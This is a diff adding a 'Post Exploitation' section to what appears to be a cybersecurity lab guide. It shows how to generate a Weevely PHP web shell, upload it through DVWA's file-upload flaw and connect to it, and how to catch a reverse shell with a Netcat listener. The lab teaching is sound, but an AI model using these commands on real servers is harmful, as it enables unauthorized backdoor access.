@@ -437,6 +437,44 @@ We can any Interface from the list and capture the live network traffic.
 
 ***
 
+## 10. Post Exploitation
 
+### > Weevely
 
+Weevely is a lightweight and stealthy web shell used for penetration testing and ethical hacking. Written in Python, it allows remote access to web servers by creating a backdoor through a single-line PHP script. Weevely provides a command-line interface for executing various commands, file manipulation, and privilege escalation on the target server.
 
+`weevely -help` command will give the format of the weevely command execution.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/78f69c67-5f1e-414b-be6f-fa41cff503b8)
+
+To Generate the Payload, type the following command: `weevely generate hello vulnerability.php`
+
+Here `hello` is the password for the exploit.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/23fc08b1-c42b-481f-bfc0-72bdd1fbdd05)
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/bec5504b-c2f9-4072-8b02-ee20b7a87e9e)
+
+Upload the Generated Exploit in DVWA File Upload Vulnerability Column.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/99d5e81a-fdec-4244-8b04-198d6d93e101)
+
+To get reverse shell, type the following command: `weevely http://10.11.137.86/dvwa/hackable/uploads/vulnerability.php hello`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/079cb455-e778-49e6-8d07-154dee56815a)
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/104da640-b240-4de7-915b-348e290197a5)
+
+***
+
+### > Netcat
+
+Netcat, often referred to as "nc," is a versatile networking utility used for reading from and writing to network connections. It can function as a simple TCP or UDP client or server, facilitating data transfer across networks. Netcat is commonly used for port scanning, file transfers, and establishing network connections.
+
+For this Demonstration, we are generating reverse_tcp and upload in the dvwa file upload vulnerability and run netcat to listen and gain shell of the server.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/2d6bb3f0-e239-4764-a252-5bb91a261b50)
+
+Type the following command to listen the traffic: `nc -lvnp 9000 `
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/6a357cce-c3db-4fea-9e62-b8f3e170f3e8)
